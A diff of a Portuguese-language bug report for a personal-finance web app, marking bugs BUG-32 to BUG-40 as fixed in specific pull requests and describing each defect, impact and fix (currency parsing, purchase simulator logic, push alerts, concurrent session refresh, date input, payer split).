 - **Problema:** `setInicializado(false)` roda antes do `await invalidateQueries`; o efeito reaplica o dado antigo do cache.
 - **Impacto:** card mostra "padrão do servidor", mas o formulário segue com provedor/modelos antigos; um "Salvar" recria a configuração removida. O teste (`ConfiguracaoLlmPage.test.tsx:195-207`) só verifica a chamada.
 - **Correção:** após o `await`, aplicar o resultado (`qc.fetchQuery` → `aplicarConfiguracao`).
 
 #### BUG-32 — Fechamento do mês: falhas de consulta e de fechar/reabrir são silenciosas
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #513 · **Origem:** features-c
 - **Onde:** `features/fechamento/FechamentoPage.tsx:26-28`.
 - **Problema:** `useQuery` só usa `data`/`isLoading`; as mutations `fechar`/`reabrir` não têm `onError`; "Fechar mês" não pede confirmação.
 - **Impacto:** recusa 409/422 → botão volta ao normal sem mensagem; GET com 4xx deixa só o cabeçalho.
 - **Correção:** `PageState` de erro, `onError` com `notify` + refetch do checklist, confirmação inline.
 
 #### BUG-33 — Simulador de compra interpreta "1.500,00" como R$ 1,50
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (valor com `CurrencyInput`) · **Origem:** features-c
 - **Onde:** `features/simulador/SimuladorCompraPage.tsx:100`.
 - **Problema:** `valor.replace(/[^\d,.-]/g,'').replace(',', '.')` → "1.500.00" → `parseFloat` = 1.5.
 - **Impacto:** simulação inteira calculada sobre R$ 1,50.
 - **Correção:** usar `shared/CurrencyInput` (atenção a BUG-38).
 
 #### BUG-34 — Simulador trata a compra à vista como despesa mensal e pode recomendar parcelar com juros
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (à vista não soma à despesa mensal; recomenda à vista quando o saldo cobre e preserva um mês de despesas, parcelado só com reserva comprometida ou saldo insuficiente; "meses para recuperar" não se aplica ao parcelado; resultado só com dados carregados e erro com nova tentativa) · **Origem:** features-c
 - **Onde:** `features/simulador/usePurchaseSimulator.ts:56, 67, 96-100`; `features/simulador/SimuladorCompraPage.tsx:96-98`.
 - **Problema:** `comprometimentoAposCompra` à vista soma o valor cheio à despesa do mês; enquanto as queries carregam, saldo/receita são 0 (alertas falsos, sem loading/erro); `mesesParaRecuperar` do parcelado não tem significado.
 - **Impacto:** compra de R$ 5.000 com saldo de R$ 50.000 → "Recomendado: 12x" pagando ~R$ 1.000 de juros.
 - **Correção:** à vista decidir por saldo remanescente; recomendar parcelado só com juros = 0 ou reserva comprometida; bloquear o resultado até os dados carregarem.
 
 #### BUG-35 — Alertas: ativar/desativar push altera `pushAtivo` só no estado local
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #513 · **Origem:** features-c
 - **Onde:** `features/alertas/AlertasConfigPage.tsx:239-242, 250-258`.
 - **Problema:** `handleSubscribePush` registra a subscription e mostra "Push ativado", mas `pushAtivo: true` só persiste se o usuário clicar em "Salvar configurações". E-mail destinatário não é validado quando `emailAtivo`; texto "use Chrome ou Firefox" não cobre iOS (push só com PWA instalado).
 - **Impacto:** usuário ativa, vê sucesso, sai → nenhuma notificação chega.
 - **Correção:** salvar a configuração na própria ação; validar e-mail; ajustar o texto para iOS.
 
 #### BUG-36 — Refresh concorrente (duas abas / dois caminhos) derruba a sessão perdedora
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** core
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #512 (`services/http/session-refresh.ts`: promise única compartilhada pelo interceptor e pelo `ProtectedRoute`, Web Lock `cf-refresh` entre abas e segunda tentativa antes de encerrar a sessão) · **Origem:** core
 - **Onde:** `routes/ProtectedRoute.tsx:45`; `services/http/api-client.ts:36-54`; `backend:AuthAppService.cs:60-88` (rotação revoga o token usado).
 - **Problema:** dois caminhos independentes de refresh; dedupe só por aba.
 - **Impacto:** navegador restaura duas abas → uma recebe 401 → login com "Sessão expirada"; em dev o StrictMode reproduz.
@@ -514,21 +514,21 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 - **Correção:** decidir o modo com `matchMedia('(min-width:1024px)')` (hook de `AppDataTable.tsx:128-155` extraído para `hooks/useMediaQuery`) e renderizar `children` uma vez; aproveitar para mostrar contagem de filtros ativos.
 
 #### BUG-38 — `CurrencyInput`: "1.500" vira R$ 1,50
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** ui-base
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (sem vírgula, `^\d{1,3}(\.\d{3})+$` é milhar; testes para `1.500`, `1.234.567`, `12.5`) · **Origem:** ui-base
 - **Onde:** `shared/currency.ts:58-79` (`parseEditableCurrencyInput`), usado por `shared/CurrencyInput.tsx:41,48` em 10 telas; teste `currency.test.ts:82-84`.
 - **Problema:** sem vírgula, o ponto é tratado como decimal; com dois pontos (`'1.234.567'`) retorna `null` e o campo é limpo sem aviso.
 - **Impacto:** usuário digita "1.500" e grava 1,50 se não reparar.
 - **Correção:** sem vírgula, tratar `^\d{1,3}(\.\d{3})+$` como milhar; manter `1234.56` como decimal; testes para `1.500`, `1.234.567`, `12.5`.
 
 #### BUG-39 — `DateInput` mantém texto parcial na tela enquanto o valor do formulário continua o antigo
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** ui-base
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (`onBlur` descarta o texto parcial; `aria-label` dos dias fora do mês com a data real e contraste legível) · **Origem:** ui-base
 - **Onde:** `components/forms/DateInput.tsx:401-412, 431, 440-456` (sem `onBlur`); `:274`, `:281`.
 - **Problema:** `typed` só é limpo com data completa, Enter válido ou Esc. Além disso o `aria-label` dos dias fora do mês usa `viewMonth` e o contraste dessas células clicáveis é 1,13:1.
 - **Impacto:** tela mostra "10/12/20" e o formulário envia 2026-12-10.
 - **Correção:** `onBlur` → `setTyped(null)` (opcionalmente sinalizar erro); corrigir `aria-label` e estilo dos dias fora do mês.
 
 #### BUG-40 — Lançamento rápido: divisão entre pagadores pode ser enviada sem fechar com o valor
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** ui-base
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #514 (`podeSalvar` exige que a divisão feche; mudar o valor limpa `membrosValores`; divisão em centavos) · **Origem:** ui-base
 - **Onde:** `components/quick-launch/QuickLaunchButton.tsx:445-454, 577-579, 592, 894-908, 1008-1010`.
 - **Problema:** `membrosValores` não é recalculado quando `valor` muda nem validado no submit.
 - **Impacto:** valor 100 dividido `[70,30]`, depois valor 200 → UI mostra "faltam R$ 100,00" mas "Lançar" envia a soma errada (resultado depende da validação do backend).
